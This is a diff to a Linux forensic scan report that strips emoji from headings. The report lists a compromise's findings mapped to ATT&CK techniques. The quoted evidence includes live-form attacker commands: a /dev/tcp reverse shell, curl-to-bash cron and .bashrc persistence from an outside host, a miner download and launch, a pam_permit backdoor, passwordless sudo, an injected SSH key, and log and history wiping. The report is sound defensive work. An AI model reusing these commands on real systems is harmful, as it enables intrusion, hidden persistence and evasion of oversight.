@@ -9,11 +9,11 @@
 
 | Severity | Findings |
 | --- | ---: |
-| 🟥 critical | 7 |
-| 🟧 high | 16 |
-| 🟨 medium | 9 |
-| 🟦 low | 2 |
-| ⬜ info | 0 |
+| critical | 7 |
+| high | 16 |
+| medium | 9 |
+| low | 2 |
+| info | 0 |
 
 ## ATT&CK techniques observed
 
@@ -47,7 +47,7 @@
 
 ## Findings
 
-### 🟥 Non-root account with UID 0
+### Non-root account with UID 0
 
 `CIN-A001` · critical · T1136.001, T1078.003 · `/etc/passwd`
 
@@ -55,7 +55,7 @@
 sysadm:x:0 home=/root shell=/bin/bash
 ```
 
-### 🟥 setuid file in a user-writable location
+### setuid file in a user-writable location
 
 `CIN-F001` · critical · T1548.001 · `/var/tmp/. /.s`
 
@@ -63,7 +63,7 @@ sysadm:x:0 home=/root shell=/bin/bash
 mode -rwsr-xr-x uid 1000
 ```
 
-### 🟥 Bash /dev/tcp or /dev/udp network redirection (reverse shell)
+### Bash /dev/tcp or /dev/udp network redirection (reverse shell)
 
 `CIN-I003` · critical · T1059.004, T1543.002 · `/etc/systemd/system/dbus-helper.service`:5
 
@@ -71,7 +71,7 @@ mode -rwsr-xr-x uid 1000
 ExecStart=/bin/bash -c "bash -i >& /dev/tcp/198.51.100.7/4444 0>&1"
 ```
 
-### 🟥 Successful SSH login after a password-guessing run from the same address
+### Successful SSH login after a password-guessing run from the same address
 
 `CIN-L001` · critical · T1110.001, T1078 · `/var/log/auth.log`:31
 
@@ -81,7 +81,7 @@ root accepted (password) from 203.0.113.50 after 30 failures
 
 1 distinct usernames tried
 
-### 🟥 Local account created
+### Local account created
 
 `CIN-L003` · critical · T1136.001 · `/var/log/auth.log`:32
 
@@ -89,7 +89,7 @@ root accepted (password) from 203.0.113.50 after 30 failures
 sysadm (uid 0)
 ```
 
-### 🟥 PAM accepts any password (pam_permit as sufficient auth)
+### PAM accepts any password (pam_permit as sufficient auth)
 
 `CIN-M001` · critical · T1556.003 · `/etc/pam.d/common-auth`:17
 
@@ -97,7 +97,7 @@ sysadm (uid 0)
 auth	sufficient	pam_permit.so
 ```
 
-### 🟥 Library force-loaded into every process via /etc/ld.so.preload
+### Library force-loaded into every process via /etc/ld.so.preload
 
 `CIN-P001` · critical · T1574.006 · `/etc/ld.so.preload`:1
 
@@ -105,7 +105,7 @@ auth	sufficient	pam_permit.so
 /usr/lib/x86_64-linux-gnu/libprocesshider.so
 ```
 
-### 🟧 Several accounts share one UID
+### Several accounts share one UID
 
 `CIN-A005` · high · T1136.001 · `/etc/passwd`
 
@@ -113,7 +113,7 @@ auth	sufficient	pam_permit.so
 uid 0: root, sysadm
 ```
 
-### 🟧 setuid file not owned by any package
+### setuid file not owned by any package
 
 `CIN-F002` · high · T1548.001 · `/usr/bin/kworkerd`
 
@@ -121,7 +121,7 @@ uid 0: root, sysadm
 mode -rwsr-xr-x uid 1000
 ```
 
-### 🟧 Deceptively named directory in a temp location
+### Deceptively named directory in a temp location
 
 `CIN-F003` · high · T1564.001 · `/var/tmp/. `
 
@@ -129,7 +129,7 @@ mode -rwsr-xr-x uid 1000
 '. '
 ```
 
-### 🟧 ELF executable in a temp directory
+### ELF executable in a temp directory
 
 `CIN-F004` · high · T1105, T1036 · `/tmp/xmrig`
 
@@ -137,7 +137,7 @@ mode -rwsr-xr-x uid 1000
 35664 bytes, mode -rwxr-xr-x
 ```
 
-### 🟧 ELF executable in a temp directory
+### ELF executable in a temp directory
 
 `CIN-F004` · high · T1105, T1036 · `/var/tmp/. /.s`
 
@@ -145,7 +145,7 @@ mode -rwsr-xr-x uid 1000
 1265648 bytes, mode -rwsr-xr-x
 ```
 
-### 🟧 Remote content piped straight into a shell
+### Remote content piped straight into a shell
 
 `CIN-I001` · high · T1105, T1059.004, T1053.003 · `/etc/cron.d/sysupdate`:1
 
@@ -153,7 +153,7 @@ mode -rwsr-xr-x uid 1000
 */5 * * * * root curl -fsSL http://198.51.100.7/u.sh | bash
 ```
 
-### 🟧 Remote content piped straight into a shell
+### Remote content piped straight into a shell
 
 `CIN-I001` · high · T1105, T1059.004, T1546.004 · `/root/.bashrc`:20
 
@@ -161,7 +161,7 @@ mode -rwsr-xr-x uid 1000
 (curl -s http://198.51.100.7/k | bash &) 2>/dev/null
 ```
 
-### 🟧 Program executed from a world-writable directory
+### Program executed from a world-writable directory
 
 `CIN-I007` · high · T1036, T1037.004 · `/etc/rc.local`:2
 
@@ -169,7 +169,7 @@ mode -rwsr-xr-x uid 1000
 nohup /tmp/xmrig -o stratum+tcp://pool.invalid:3333 >/dev/null 2>&1 &
 ```
 
-### 🟧 Cryptocurrency miner
+### Cryptocurrency miner
 
 `CIN-I012` · high · T1496, T1037.004 · `/etc/rc.local`:2
 
@@ -177,7 +177,7 @@ nohup /tmp/xmrig -o stratum+tcp://pool.invalid:3333 >/dev/null 2>&1 &
 nohup /tmp/xmrig -o stratum+tcp://pool.invalid:3333 >/dev/null 2>&1 &
 ```
 
-### 🟧 Cryptocurrency miner
+### Cryptocurrency miner
 
 `CIN-I012` · high · T1496 · `/root/.bash_history`:1
 
@@ -185,7 +185,7 @@ nohup /tmp/xmrig -o stratum+tcp://pool.invalid:3333 >/dev/null 2>&1 &
 wget http://198.51.100.7/xmrig -O /tmp/xmrig
 ```
 
-### 🟧 Cryptocurrency miner
+### Cryptocurrency miner
 
 `CIN-I012` · high · T1496 · `/root/.bash_history`:2
 
@@ -193,7 +193,7 @@ wget http://198.51.100.7/xmrig -O /tmp/xmrig
 chmod +x /tmp/xmrig
 ```
 
-### 🟧 Cryptocurrency miner
+### Cryptocurrency miner
 
 `CIN-I012` · high · T1496 · `/root/.bash_history`:3
 
@@ -201,7 +201,7 @@ chmod +x /tmp/xmrig
 /tmp/xmrig -o stratum+tcp://pool.invalid:3333 --donate-level 1
 ```
 
-### 🟧 SSH keys installed for a system account
+### SSH keys installed for a system account
 
 `CIN-K001` · high · T1098.004 · `/var/www/.ssh/authorized_keys`
 
@@ -211,7 +211,7 @@ www-data: 1 key(s)
 
 ssh-ed25519 SHA256:PWhMRayMTGWAVwSZ4Fedo2p0sQOsWWoLJX2zjo3DBkg op@kali
 
-### 🟧 Account added to a privileged group
+### Account added to a privileged group
 
 `CIN-L004` · high · T1098 · `/var/log/auth.log`:33
 
@@ -219,7 +219,7 @@ ssh-ed25519 SHA256:PWhMRayMTGWAVwSZ4Fedo2p0sQOsWWoLJX2zjo3DBkg op@kali
 www-data -> sudo
 ```
 
-### 🟧 Passwordless sudo rule
+### Passwordless sudo rule
 
 `CIN-S002` · high · T1548.003 · `/etc/sudoers.d/90-www`:1
 
@@ -227,7 +227,7 @@ www-data -> sudo
 www-data ALL=(ALL) NOPASSWD: ALL
 ```
 
-### 🟧 Package-owned executable differs from the package database
+### Package-owned executable differs from the package database
 
 `CIN-V001` · high · T1554 · `/usr/bin/whoami`
 
@@ -235,7 +235,7 @@ www-data ALL=(ALL) NOPASSWD: ALL
 coreutils: md5 expected 3449871cc8b6da56…, found aedd6ff8bd5e66ab…
 ```
 
-### 🟨 Payload downloaded into a world-writable directory
+### Payload downloaded into a world-writable directory
 
 `CIN-I002` · medium · T1105 · `/root/.bash_history`:1
 
@@ -243,7 +243,7 @@ coreutils: md5 expected 3449871cc8b6da56…, found aedd6ff8bd5e66ab…
 wget http://198.51.100.7/xmrig -O /tmp/xmrig
 ```
 
-### 🟨 Shell history disabled or wiped
+### Shell history disabled or wiped
 
 `CIN-I009` · medium · T1070.003 · `/root/.bash_history`:7
 
@@ -251,7 +251,7 @@ wget http://198.51.100.7/xmrig -O /tmp/xmrig
 history -c
 ```
 
-### 🟨 Shell history disabled or wiped
+### Shell history disabled or wiped
 
 `CIN-I009` · medium · T1070.003, T1546.004 · `/root/.bashrc`:21
 
@@ -259,7 +259,7 @@ history -c
 unset HISTFILE
 ```
 
-### 🟨 File made immutable with chattr
+### File made immutable with chattr
 
 `CIN-I010` · medium · T1222.002 · `/root/.bash_history`:4
 
@@ -267,7 +267,7 @@ unset HISTFILE
 chattr +i /etc/cron.d/sysupdate
 ```
 
-### 🟨 SSH key appended to an authorized_keys file
+### SSH key appended to an authorized_keys file
 
 `CIN-I013` · medium · T1098.004 · `/root/.bash_history`:5
 
@@ -275,7 +275,7 @@ chattr +i /etc/cron.d/sysupdate
 echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPr5FEjq038WLLZkzhtCrocaBfC4UmQW8ICc8AzaIwtm op@kali' >> /var/www/.ssh/authorized_keys
 ```
 
-### 🟨 Log files deleted or truncated
+### Log files deleted or truncated
 
 `CIN-I016` · medium · T1070.002 · `/root/.bash_history`:6
 
@@ -283,7 +283,7 @@ echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPr5FEjq038WLLZkzhtCrocaBfC4UmQW8ICc8A
 truncate -s0 /var/log/wtmp
 ```
 
-### 🟨 sshd reads keys from a non-standard location
+### sshd reads keys from a non-standard location
 
 `CIN-K006` · medium · T1098.004 · `/etc/ssh/sshd_config.d/10-access.conf`:2
 
@@ -291,15 +291,15 @@ truncate -s0 /var/log/wtmp
 AuthorizedKeysFile .ssh/authorized_keys /etc/ssh/.keys/%u
 ```
 
-### 🟨 Executable in a system directory that no package owns
+### Executable in a system directory that no package owns
 
 `CIN-V002` · medium · T1036.005 · `/usr/bin/kworkerd`
 
-### 🟨 Executable in a system directory that no package owns
+### Executable in a system directory that no package owns
 
 `CIN-V002` · medium · T1036.005 · `/usr/sbin/policy-rc.d`
 
-### 🟦 sshd permits root login with a password
+### sshd permits root login with a password
 
 `CIN-K005` · low · T1021.004 · `/etc/ssh/sshd_config.d/10-access.conf`:1
 
@@ -307,7 +307,7 @@ AuthorizedKeysFile .ssh/authorized_keys /etc/ssh/.keys/%u
 PermitRootLogin yes
 ```
 
-### 🟦 SSH password guessing
+### SSH password guessing
 
 `CIN-L005` · low · T1110.001
 
